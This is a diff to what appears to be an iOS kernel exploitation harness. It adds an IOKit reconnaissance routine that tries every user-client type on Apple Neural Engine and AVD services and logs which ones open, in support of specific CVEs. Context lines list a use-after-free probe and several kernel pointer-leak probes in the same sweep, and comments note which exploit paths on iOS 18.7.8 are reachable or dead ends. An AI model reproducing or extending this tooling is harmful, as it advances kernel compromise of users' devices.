@@ -2885,6 +2885,47 @@ static void iosf_uaf_probe(void)
     IOObjectRelease(svc);
 }
 
+// ===== ANE user-client recon =====
+// CVE-2026-84494/112696/28928 live in ANE paths beyond the MIL model
+// route. Census showed H11ANEIn type1 OPEN, others e00002c7; check every
+// plausible ANE service x type 0..15 for any openable user client
+// (e.g. DirectPath interfaces used by the other CVEs).
+static void ane_recon_probe(void)
+{
+    log_line("[i] anerecon: ANE user-client census start\n");
+    const char *pats[] = { "H11ANEIn", "AppleH11ANE", "ANE", "AppleAVD" };
+    int opened = 0;
+    for (unsigned p = 0; p < sizeof(pats)/sizeof(pats[0]); p++) {
+        io_iterator_t it = IO_OBJECT_NULL;
+        if (IOServiceGetMatchingServices(kIOMainPortDefault,
+                IOServiceMatching((char *)pats[p]), &it) != KERN_SUCCESS)
+            continue;
+        io_object_t e;
+        int n = 0;
+        while ((e = IOIteratorNext(it)) != IO_OBJECT_NULL && n < 8) {
+            n++;
+            char name[128] = "?";
+            IORegistryEntryGetName(e, name);
+            for (uint32_t t = 0; t <= 15; t++) {
+                io_connect_t c = MACH_PORT_NULL;
+                kern_return_t kr = IOServiceOpen(e, mach_task_self(), t, &c);
+                if (kr == KERN_SUCCESS && c != MACH_PORT_NULL) {
+                    printf("[i] anerecon: OPEN %s type=%u conn=0x%x\n",
+                           name, t, (unsigned)c);
+                    sum_line("anerecon: OPEN %s type=%u", name, t);
+                    opened++;
+                    IOServiceClose(c);
+                }
+            }
+            IOObjectRelease(e);
+        }
+        IOObjectRelease(it);
+    }
+    printf("[i] anerecon: done opened=%d\n", opened);
+    sum_line("anerecon: done opened=%d", opened);
+    log_line("[i] anerecon: done\n");
+}
+
 // ===== CVE-2026-64747 AppleAVE2UserClient direct IOKit probe =====
 // Wire format RE'd from macOS kext 905.40.1 (github.com/eddinos2/CVE-2026-64747).
 // iOS 18.7.8 kext = 803.73.1 (from kernelcache Info.plist). Selector table may
@@ -3628,6 +3669,7 @@ static void ane_coreml_probe(void)
         // keystore_probe dropped - sel0/1 are ping selectors, dead end
         // ave_recon dropped - VT clamps dims before kernel, 64747 unreachable via VT
         SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
+        SWEEP_PHASE(ane_recon_probe);      // ANE/AVD user-client type census (84494/112696/28928)
         SWEEP_PHASE(aio_kq_leak_probe);  // 84530 AIO kqueue kn_sdata kernel heap ptr leak
         SWEEP_PHASE(cmsg_leak_probe);    // 43654 sbcreatecontrol CMSG padding heap leak
         SWEEP_PHASE(iointerest_leak_probe); // 65371 console-security interest KVA leak
